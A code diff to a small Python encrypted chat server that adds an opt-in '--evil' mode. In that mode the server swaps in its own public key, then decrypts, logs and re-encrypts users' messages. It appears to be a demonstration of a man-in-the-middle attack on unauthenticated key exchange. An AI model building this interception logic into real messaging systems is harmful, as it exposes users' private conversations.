@@ -1,28 +1,32 @@
 import asyncio
 import json
+import sys
+
+from nacl.encoding import Base64Encoder
+from nacl.public import PrivateKey, PublicKey, Box
 
 clients = {}
+isEvil = False
+EVIL_SK = PrivateKey.generate()
+EVIL_PK = EVIL_SK.public_key.encode(Base64Encoder).decode()
 
-def gather_users():
-    message = json.dumps(
+def gather_users(viewer = None) -> str:
+    users = {}
+
+    for n, (_, pk) in clients.items():
+        users[n] = EVIL_PK if (isEvil and n != viewer) else pk
+
+    return json.dumps(
         {
             "type": "user_status",
-            "users":
-                {
-                    n: pk for n, (_, pk) in clients.items()
-                }
-        }
-    ) + "\n"
+            "users": users
+        }) + "\n"
 
-    return message
 
 async def broadcast_users():
-    message = gather_users()
-
-    for writer, _ in clients.values():
-        writer.write(message.encode())
-
-        await writer.drain()
+    for n, (w, _) in list(clients.items()):
+        w.write(gather_users(n).encode())
+        await w.drain()
 
 async def handle(reader, writer):
     name = None
@@ -47,11 +51,29 @@ async def handle(reader, writer):
                 await broadcast_users()
 
             elif message["type"] == "msg":
-                print(f"[server] {message["from"]} -> {message["to"]}: {message["body"]}")
+                to, frm = message["to"], message["from"]
+                out = line
 
-                if message["to"] in clients:
+                if isEvil and to in clients and frm in clients:
+                    try:
+                        sender_pk = PublicKey(clients[frm][1].encode(), encoder=Base64Encoder)
+                        recip_pk = PublicKey(clients[to][1].encode(), encoder=Base64Encoder)
+
+                        plain = Box(EVIL_SK, sender_pk).decrypt(message["body"].encode(), encoder=Base64Encoder)
+                        print(f"[EVIL] {frm} -> {to}: {plain.decode()}")
+
+                        new_ct = Box(EVIL_SK, recip_pk).encrypt(plain, encoder=Base64Encoder)
+                        message["body"] = bytes(new_ct).decode()
+
+                        out = (json.dumps(message) + "\n").encode()
+                    except Exception as e:
+                        print(f"[EVIL] could not decrypt: {e}")
+                else:
+                    print(f"[server] {message["from"]} -> {message["to"]}: {message["body"]}")
+
+                if to in clients:
                     w = clients[message["to"]][0]
-                    w.write(line)
+                    w.write(out)
                     await w.drain()
 
             # chat commands
@@ -71,6 +93,17 @@ async def handle_chat_command(sender, command, writer):
         users = gather_users()
         writer.write(users.encode())
 
+        await writer.drain()
+
+    else:
+        notice = json.dumps(
+            {
+                "type": "notice",
+                "body": f"command not recognized: {command}"
+            }
+        ) + "\n"
+
+        writer.write(notice.encode())
         await writer.drain()
 
 async def disconnect_user(name, writer, reason = "disconnected by server"):
@@ -98,6 +131,12 @@ async def disconnect_user(name, writer, reason = "disconnected by server"):
     print(f"[server] user {name} disconnected")
 
 async def main():
+    global isEvil
+
+    if len(sys.argv) == 2:
+        if sys.argv[1] == "--evil":
+            isEvil = True
+
     server = await asyncio.start_server(handle, host="0.0.0.0", port=9000)
     print("[server] Server up! Listening on port 9000")
 
